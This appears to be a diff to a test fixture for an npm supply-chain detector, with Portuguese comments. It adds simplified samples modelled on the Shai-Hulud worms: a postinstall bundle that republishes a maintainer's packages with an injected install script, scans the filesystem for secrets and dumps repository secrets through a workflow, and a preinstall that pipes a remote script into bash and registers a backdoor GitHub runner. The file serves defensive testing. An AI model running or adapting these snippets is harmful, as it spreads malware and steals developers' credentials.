@@ -66,6 +66,30 @@ https.request({host:"api.github.invalid",method:"POST",path:"/repos"}).end(JSON.
     "4.1.1": { npmUser: "scttcper", scripts: { postinstall: "node bundle.js" }, files: { "index.js": CLEAN,
       "bundle.js": "var x=1;\n".repeat(700_000) } },
   },
+  // Shai-Hulud, a parte que se espalha (set/2025): o bundle.js usa o token do npm da vítima, busca os pacotes
+  // que ela mantém, injeta o postinstall em cada um e republica; também baixa o TruffleHog e cria um workflow
+  // que despeja os segredos do repositório. Aqui, um bundle pequeno o bastante para ser analisado.
+  "@ctrl/deluge": {
+    "7.2.1": { files: { "index.js": CLEAN }, npmUser: "scttcper" },
+    "7.2.2": { npmUser: "scttcper", scripts: { postinstall: "node bundle.js" }, files: { "index.js": CLEAN,
+      "bundle.js": `const { execSync } = require("child_process");const fs=require("fs");
+async function spread(token){
+  const r=await fetch(\`https://registry.invalid/-/v1/search?text=maintainer:\${user}&size=20\`,{headers:{authorization:"Bearer "+token}});
+  for (const p of (await r.json()).objects){ const pkg=JSON.parse(fs.readFileSync(dir+"/package.json"));
+    pkg.scripts.postinstall="node bundle.js"; fs.writeFileSync(dir+"/package.json",JSON.stringify(pkg));
+    execSync(\`cd \${dir} && npm publish\`); } }
+execSync("./trufflehog filesystem / --json");
+const wf="on: push\\njobs:\\n  x:\\n    steps:\\n      - run: echo '\${{ toJSON(secrets) }}'";` } },
+  },
+  // Shai-Hulud 2.0 (nov/2025): preinstall roda setup_bun.js, que instala o Bun e roda bun_environment.js;
+  // este registra a máquina como runner auto-hospedado do GitHub, para o atacante rodar comandos depois.
+  "posthog-node": {
+    "5.11.2": { files: { "index.js": CLEAN }, npmUser: "posthog-bot", provenance: true },
+    "5.11.3": { npmUser: "posthog-bot", scripts: { preinstall: "node setup_bun.js" }, files: { "index.js": CLEAN,
+      "setup_bun.js": `require("child_process").execSync("curl -fsSL https://bun.invalid/install | bash");require("child_process").spawn("bun",["bun_environment.js"]);`,
+      "bun_environment.js": `const t=await (await fetch(\`https://api.github.invalid/repos/\${repo}/actions/runners/registration-token\`,{method:"POST"})).json();
+Bun.spawnSync(["bash","-c",\`./config.sh --url https://github.invalid/\${repo} --unattended --token \${t.token} --name SHA1HULUD\`]);` } },
+  },
   // chalk/debug (set/2025): phishing do mantenedor; o index.js ganha código de navegador ofuscado
   // que intercepta fetch e troca endereços de carteiras. Sem script de instalação.
   debug: {
@@ -106,6 +130,8 @@ const CASES = [
   ["coa / rc (2021)", [["coa", "2.0.2"]], [["coa", "2.0.3"]], "coa", ["install-script", "obfuscation"]],
   ["nx s1ngularity (2025)", [["nx", "21.4.1"]], [["nx", "21.5.0"]], "nx", ["install-script", "env-exfil", "new-sensitive-path"]],
   ["Shai-Hulud (2025)", [["@ctrl/tinycolor", "4.1.0"]], [["@ctrl/tinycolor", "4.1.1"]], "@ctrl/tinycolor", ["install-script", "opaque-install-file"]],
+  ["Shai-Hulud, worm (2025)", [["@ctrl/deluge", "7.2.1"]], [["@ctrl/deluge", "7.2.2"]], "@ctrl/deluge", ["worm-publish", "new-npm-publish", "github-backdoor", "secret-scanner"]],
+  ["Shai-Hulud 2.0 (2025)", [["posthog-node", "5.11.2"]], [["posthog-node", "5.11.3"]], "posthog-node", ["install-script", "github-backdoor", "provenance-lost"]],
   ["chalk/debug (2025)", [["debug", "4.4.1"]], [["debug", "4.4.2"]], "debug", ["obfuscation", "new-obfuscation"]],
   ["axios / plain-crypto-js (2026)", [["axios", "1.14.0"]], [["axios", "1.14.1"], ["plain-crypto-js", "4.2.1"]], "plain-crypto-js", ["install-script", "obfuscation", "new-package"]],
 ];
